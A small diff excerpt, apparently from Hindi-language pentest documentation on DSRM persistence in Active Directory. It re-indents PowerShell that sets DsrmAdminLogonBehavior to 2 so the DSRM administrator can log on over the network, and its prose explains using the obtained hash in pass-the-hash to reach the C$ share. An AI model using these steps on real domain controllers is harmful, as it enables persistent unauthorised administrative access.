@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 प्राप्त hash का उपयोग pass-the-hash session में administrative `C$` share जैसे resources तक पहुंचने के लिए किया जा सकता है। इस local account के लिए `/domain` value के रूप में domain controller के computer name का उपयोग करें:<sup>[[3]](#references)</sup>
